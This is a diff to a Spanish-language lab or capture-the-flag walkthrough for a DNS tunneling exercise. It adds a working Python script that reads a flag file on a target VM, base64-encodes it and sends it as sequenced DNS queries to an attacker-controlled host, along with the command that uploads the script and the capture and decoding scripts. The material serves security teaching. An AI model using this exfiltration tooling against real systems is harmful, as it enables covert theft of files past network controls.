@@ -277,89 +277,142 @@ echo
 
 ## 6. Chop Chop (igual, con más datos por query)
 
-Acá el flag no entra en una sola etiqueta DNS, así que hay que fragmentarlo en varias queries con
-sufijo `.tmp` y reordenarlas — un script con `scapy` hace todo eso solo (junta los labels antes
-del `.tmp` de cada query, sin importar si vienen en uno o dos fragmentos, y decodifica):
-
-```bash
-cat > /tmp/g2_dns_capture.py << 'EOF'
-import base64
-from scapy.all import sniff, DNSQR
-
-parts = {}
-
-def handle(pkt):
-    if pkt.haslayer(DNSQR):
-        qname = pkt[DNSQR].qname.decode(errors="replace").rstrip(".")
-        labels = qname.split(".")
-        if not labels or labels[-1] != "tmp":
-            return  # ruido de fondo (DNS normal del sistema), no es nuestra exfiltración
-        labels = labels[:-1]
-        parts[pkt.time] = "".join(labels)
-        print("query:", qname)
-
-print("Escuchando UDP/53... (lanza ahora el httpx de abajo en otra terminal)")
-sniff(filter="udp port 53", prn=handle, timeout=30)
-
-b64str = "".join(parts[t] for t in sorted(parts))
-print("\nbase64 concatenado:", b64str)
-padding = "=" * (-len(b64str) % 4)
-try:
-    print("decodificado:", base64.b64decode(b64str + padding).decode(errors="replace"))
-except Exception as e:
-    print("no se pudo decodear directo, revisar manualmente:", e)
-EOF
-sudo python3 /tmp/g2_dns_capture.py
-```
-
-Si falta `scapy`: `sudo apt install -y python3-scapy`.
-
-El flag de finn es muy grande para una sola query. El script que sube a la VM es en **Python**
-(más cómodo que bash para base64 + queries) — importante configurar `dig` sin timeouts ni retries
-largos (`+time=1 +retry=0`), porque tu Kali no tiene un server DNS real respondiendo esas queries,
-así que cada una va a esperar el timeout completo igual: sin eso, el script se pasa de los 5
-segundos que te da el ejecutor y lo corta a la mitad.
+El flag de finn no entra en una sola query DNS, así que cada query lleva un **número de secuencia**
+(`seq-total`) además de los datos — así se puede reordenar y detectar fragmentos faltantes sin
+depender del orden de llegada. El script manda todas las queries con un solo proceso `dig -f`
+(modo batch, lee todas las queries de un archivo) en vez de abrir un proceso `dig` por fragmento —
+mucho más rápido, importante porque el ejecutor corta el script a los **5 segundos** y tu Kali no
+tiene un server DNS real respondiendo (cada query esperaría su timeout si se mandaran una por una).
 
 ```bash
 cat > ex.sh << 'EOF'
 #!/usr/bin/env python3
 import base64
 import subprocess
+import tempfile
+import os
+import sys
 
-KALI_IP = "10.168.192.2"
-CHUNK = 63  # limite de una etiqueta DNS
+FLAG = sys.argv[1] if len(sys.argv) > 1 else "/home/finn/finn_flag"
+DNS_SERVER = sys.argv[2] if len(sys.argv) > 2 else "10.168.192.2"
 
-with open("/home/finn/finn_flag", "rb") as f:
-    enc = base64.b64encode(f.read()).decode().rstrip("=")
+ZONE = "exfil.test"
+CHUNK_SIZE = 220  # bytes de base64 por query (repartidos en varias etiquetas de 55)
+LABEL_SIZE = 55   # por debajo del limite de 63 de una etiqueta DNS
 
-labels = [enc[i:i + CHUNK] for i in range(0, len(enc), CHUNK)]
+with open(FLAG, "rb") as f:
+    data = f.read()
 
-# agrupamos de a 2 etiquetas por query (126 caracteres de datos, dentro del limite de 253 del nombre)
-for i in range(0, len(labels), 2):
-    qname = ".".join(labels[i:i + 2]) + ".tmp"
-    subprocess.run(
-        ["dig", "+notcp", "+nosearch", "+retry=0", "+time=1", f"@{KALI_IP}", qname, "A"],
-        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-    )
+encoded = base64.urlsafe_b64encode(data).decode().rstrip("=")
+chunks = [encoded[i:i + CHUNK_SIZE] for i in range(0, len(encoded), CHUNK_SIZE)]
+total = len(chunks)
+
+queries = []
+for index, chunk in enumerate(chunks, start=1):
+    seq = f"{index:06d}-{total:06d}"
+    labels = [chunk[i:i + LABEL_SIZE] for i in range(0, len(chunk), LABEL_SIZE)]
+    qname = ".".join([seq] + labels + [ZONE]) + "."
+    queries.append(f"@{DNS_SERVER} {qname} A +time=1 +tries=1 +notcp +noedns +nosearch")
+
+with tempfile.NamedTemporaryFile(mode="w", delete=False) as f:
+    query_file = f.name
+    f.write("\n".join(queries) + "\n")
+
+try:
+    subprocess.run(["dig", "-f", query_file], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+finally:
+    os.unlink(query_file)
 EOF
 chmod +x ex.sh
 ```
 
-**Paso 0 — probar local primero** (con el capturador de arriba ya escuchando, apuntando a vos
-mismo en vez de a la VM):
+> Uso `#!/usr/bin/env python3` en vez del `/usb/bin/python3` (typo) que menciona la consigna —
+> chequeá que exista `/usr/bin/python3` en la VM si algo falla con el shebang.
+
+**Paso 0 — probar local primero** (como pide el tip de la consigna), capturando con `tcpdump` a un
+`.pcap` en vez de leer la pantalla:
 
 ```bash
-echo -n "flag de prueba mas largo que una sola etiqueta DNS de 63 caracteres para forzar el split" > /tmp/prueba_flag_grande
-sed -e "s#/home/finn/finn_flag#/tmp/prueba_flag_grande#" -e 's/10\.168\.192\.2/127.0.0.1/' ex.sh > ex_local_test.py
-chmod +x ex_local_test.py
-./ex_local_test.py
+echo -n "flag de prueba mas largo que una sola etiqueta DNS de 63 caracteres para forzar el split en varios fragmentos" > /tmp/test_flag
+sudo tcpdump -ni lo -s0 -w /tmp/chop_test.pcap 'udp dst port 53' &
+TCPDUMP_PID=$!
+sleep 1
+
+time python3 ex.sh /tmp/test_flag 127.0.0.1
+
+sleep 1
+sudo kill "$TCPDUMP_PID" 2>/dev/null
+sleep 1
 ```
 
-Si el capturador decodifica el texto de prueba completo, subí el real:
+Si falta `tshark`: `sudo apt install -y tshark`. Extraer los nombres de query y reconstruir:
+
+```bash
+sudo tshark -r /tmp/chop_test.pcap -Y 'dns.flags.response == 0' -T fields -e dns.qry.name > /tmp/qnames_test.txt
+
+cat > /tmp/g2_chop_decode.py << 'EOF'
+import sys
+import base64
+
+qnames_file = sys.argv[1] if len(sys.argv) > 1 else "/tmp/qnames_test.txt"
+zone = sys.argv[2] if len(sys.argv) > 2 else "exfil.test"
+zone_labels = [x.lower() for x in zone.split(".")]
+
+parts = {}
+expected = None
+
+with open(qnames_file) as f:
+    for line in f:
+        labels = line.strip().rstrip(".").split(".")
+        if len(labels) < len(zone_labels) + 2:
+            continue
+        if [x.lower() for x in labels[-len(zone_labels):]] != zone_labels:
+            continue
+        try:
+            seq, total = map(int, labels[0].split("-"))
+        except ValueError:
+            continue
+        expected = total
+        parts[seq] = "".join(labels[1:-len(zone_labels)])
+
+if expected is None:
+    raise SystemExit("No se encontraron consultas validas en " + qnames_file)
+
+missing = set(range(1, expected + 1)) - set(parts)
+if missing:
+    raise SystemExit(f"Faltan fragmentos: {sorted(missing)}")
+
+encoded = "".join(parts[i] for i in range(1, expected + 1))
+encoded += "=" * (-len(encoded) % 4)
+print(base64.urlsafe_b64decode(encoded).decode(errors="replace"))
+EOF
+python3 /tmp/g2_chop_decode.py /tmp/qnames_test.txt
+```
+
+Si imprime el texto de prueba completo, el mecanismo anda — pasar al real contra la VM:
+
+📍 **Terminal 1 — capturar, igual que antes pero apuntando a la interfaz real** (`eth1`, la que da
+a la red de la VM):
+
+```bash
+sudo tcpdump -ni eth1 -s0 -w /tmp/chop.pcap 'udp dst port 53 and dst host 10.168.192.2'
+```
+
+📍 **Terminal 2 — subir y ejecutar**:
 
 ```bash
 httpx -m POST -d user 'finn' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
 ```
+
+Cortá el `tcpdump` (Ctrl+C) y decodificá:
+
+```bash
+sudo tshark -r /tmp/chop.pcap -Y 'dns.flags.response == 0' -T fields -e dns.qry.name > /tmp/qnames.txt
+python3 /tmp/g2_chop_decode.py /tmp/qnames.txt
+```
+
+> Igual que en el ejercicio 3: si el scenario viene de un soft lockup / recién reiniciado, puede
+> fallar sin que sea culpa del script — reintentar o esperar a que la VM se estabilice.
 
 > **Pregunta de la consigna — nombre de la técnica y prevención**: esto es **exfiltración de datos
 > por túnel de DNS (DNS tunneling)** — usar el campo `QNAME` de consultas DNS legítimas como canal
